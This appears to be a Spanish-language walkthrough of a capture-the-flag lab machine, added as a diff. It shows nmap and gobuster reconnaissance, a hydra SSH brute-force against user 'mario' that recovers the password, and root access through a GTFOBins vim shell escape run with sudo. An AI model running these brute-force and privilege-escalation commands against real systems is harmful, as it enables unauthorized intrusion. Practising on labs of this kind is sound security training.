@@ -1,0 +1,25 @@
+1. Reconocimiento
+- NMAP: 
+	Corro un escaneo con nmap a la 172.18.0.2 con -sC (utilizando scripts basicos) y -sV (deteccion de versiones)
+	nmap -sC -sV 172.18.0.2
+	Descubro el 22 y el 80
+- GOBUSTER:
+	Corro un reconocimiento de directorios con gobuster ayudando con un diccionario de directorios comunes
+	gobuster dir -u http://172.18.0.2 -w /usr/share/wordlists/dirb/common.txt -x php,html,js,txt
+	Esto nos dice que hay un archivo secret.php, el cual hace referencia a un usuario "mario"
+
+2. Explotacion
+
+- Hydra
+	Intento un ataque de fuerza bruta con hydra para el usuario mario por ssh
+	hydra -l mario /usr/share/wordlists/metasploit/unix_passwords.txt ssh://172.18.0.2
+	Descubro que para el usuario mario, tengo la contrasenia "chocolate"
+
+- Como obtener root
+	
+	Con el comando sudo -l, obtengo los directrios donde el usuario mario puede ejecutar como root sin contrasenia
+
+	Busco en la base GTFOBins si con vim se podria obtener una sheel privilegiada https://gtfobins.github.io/gtfobins/vim/ -> sudo vim -c ':!/bin/sh'
+
+	Si tiro el comando whoami verifico que soy root
+
